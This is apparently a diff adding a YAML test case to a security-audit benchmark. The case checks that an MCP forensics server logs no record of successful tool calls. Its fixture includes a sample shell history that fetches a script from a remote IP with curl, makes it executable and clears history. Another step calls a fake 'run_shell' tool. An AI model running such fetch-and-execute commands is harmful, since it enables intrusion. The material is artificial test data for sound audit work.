@@ -1,0 +1,85 @@
+# Matrix case P3075-001: agentic-dfir's MCP server keeps no record of the
+# calls it serves. dfir_mcp/src/dfir_mcp/server.py (63-84), the server the
+# top-level README and its docstring start (`python3 -m dfir_mcp.server`),
+# writes to stderr only when a tool raises ("tool execution failed") or the
+# name is not registered ("tool not found"); a successful call leaves
+# nothing. dfir_mcp/README.md (136) says the server "itself does not write
+# the audit log; the calling agent does".
+# This PoC starts that server (server_command: bench.sh's agentic-dfir
+# command with dfir_mcp.server instead of dfir_mcp.server_stdio), makes two
+# successful calls, one refused path and one unknown tool name, then lists
+# every file created since the first call and the server's stderr.
+case_id: P3075-001
+problem: P3075
+server: agentic-dfir
+variant: agentic-dfir-a17e90b
+commit: a17e90b8a3c5ab5431f0da9f354f315082257f99
+display: side-effect
+level: mcp
+realism: common
+realism_ko: "README가 안내하는 대로 `python3 -m dfir_mcp.server`를 MCP 서버로 등록하면 이 경로가 그대로 쓰인다. 호출 기록은 클라이언트가 따로 남기지 않는 한 어디에도 없다."
+coverage: full
+summary: Over dfir_mcp.server, two successful tool calls, a refused path and an unknown tool name create no file anywhere, and the server's stderr has a line only for the refused call and the unknown name; nothing records the two successful calls or their arguments.
+summary_ko: "`dfir_mcp.server`로 성공하는 도구 호출 두 번, 거부되는 경로 하나, 없는 도구 이름 하나를 보내면 어디에도 새 파일이 생기지 않고, 서버 표준 오류에는 거부된 호출과 없는 이름의 줄만 남는다. 성공한 두 호출과 그 인자는 어디에도 기록되지 않는다."
+symptom_ko: "이 서버는 받은 호출을 기록하지 않고, 예외가 난 호출과 없는 도구 이름만 표준 오류에 쓴다."
+expected_ko: "서버가 받은 호출마다 도구 이름, 인자, 결과 상태와 시각을 기록해야 한다."
+impact_ko: "분석가와 검토자는 서버 쪽 기록으로 어떤 증거를 어떤 인자로 분석했는지 되짚을 수 없고, 모델이 부른 성공한 분석은 흔적이 없다."
+setup_ko: "`evidence/`에 sshd 인증 로그와 셸 기록을 두고, 증거 폴더 밖에 메모 파일 하나를 둔다. README가 안내하는 `dfir_mcp.server`를 띄워 성공하는 호출 두 번, 증거 밖 경로 호출, 없는 도구 호출을 보낸 뒤, 그동안 생긴 파일과 서버 표준 오류를 본다."
+server_command: env DFIR_EVIDENCE_ROOT=${EVIDENCE} DFIR_DERIVED_ROOT=${DB_DIR}/derived /opt/agentic-dfir/.venv/bin/python -m dfir_mcp.server
+fixture:
+- path: var/log/auth.log
+  text: |
+    Mar 14 03:10:44 web01 sshd[20988]: Accepted publickey for ops from 10.20.0.5 port 50212 ssh2: ED25519 SHA256:q3H0w9Q2mR3bVtq1cY2r7c6m0Gx5e8Xv1k4Zp9sLd2E
+    Mar 14 03:12:05 web01 sshd[21011]: Failed password for invalid user oracle from 203.0.113.45 port 51122 ssh2
+    Mar 14 03:20:32 web01 sshd[21102]: Failed password for deploy from 198.51.100.17 port 40418 ssh2
+    Mar 14 03:21:02 web01 sshd[21130]: Accepted password for deploy from 198.51.100.17 port 40466 ssh2
+- path: home/deploy/.bash_history
+  text: |
+    cd /tmp
+    curl -s http://198.51.100.17/x.sh -o /tmp/.x.sh
+    chmod +x /tmp/.x.sh
+    history -c
+- path: notes/outside.txt
+  root: outside
+  text: "not evidence\n"
+steps:
+- run: touch ${TMP}/marker; sleep 1
+  note_ko: "준비: 호출 전 시각 표시를 남긴다"
+- tool: analyze_unix_auth
+  note_ko: "성공하는 호출: auth.log를 분석한다"
+  args:
+    auth_log_path: ${EVIDENCE}/var/log/auth.log
+    assumed_year: 2026
+- tool: parse_linux_shell_history
+  note_ko: "성공하는 호출: 셸 기록을 본다"
+  args:
+    history_path: ${EVIDENCE}/home/deploy/.bash_history
+- tool: parse_linux_shell_history
+  note_ko: "거부되는 호출: 증거 폴더 밖 경로를 준다"
+  args:
+    history_path: ${OUTSIDE}/notes/outside.txt
+- tool: run_shell
+  note_ko: "없는 도구 이름을 부른다"
+  args:
+    command: id
+- run: echo probe > ${DB_DIR}/probe; echo "== new files"; find / -xdev -type f -newer ${TMP}/marker 2>/dev/null | grep -v -E "^/(proc|sys|dev)/|^${TMP}/server\.log$" ; echo "== stderr"; cat ${TMP}/server.log; echo "== end"
+  note_ko: "대조용 파일 하나를 만든 뒤 호출 뒤 새로 생긴 파일과 서버 표준 오류를 본다"
+expect:
+- step: 2
+  note_ko: "인증 로그 분석은 성공한다"
+  regex: '"source": {"path": "[^"]*/var/log/auth.log", "sha256": "[0-9a-f]{64}"}, "ssh_accept_count": 2'
+- step: 4
+  note_ko: "증거 밖 경로는 거부된다"
+  regex: '(?i)traversal|outside|PathTraversal'
+- step: 6
+  note_ko: "호출 뒤 새로 생긴 파일은 대조용으로 만든 probe 하나뿐이다"
+  regex: '== new files\n[^\n]*/db/probe\n== stderr\n'
+- step: 6
+  note_ko: "표준 오류에는 거부된 호출의 줄이 있다"
+  regex: 'tool execution failed: [A-Za-z]+'
+- step: 6
+  note_ko: "표준 오류에는 없는 도구 이름의 줄이 있다"
+  regex: 'tool not found: .*run_shell'
+- step: 6
+  note_ko: "성공한 두 호출은 표준 오류에도 없다"
+  not_regex: '== stderr\n[\s\S]*(analyze_unix_auth|auth\.log|bash_history)[\s\S]*== end'
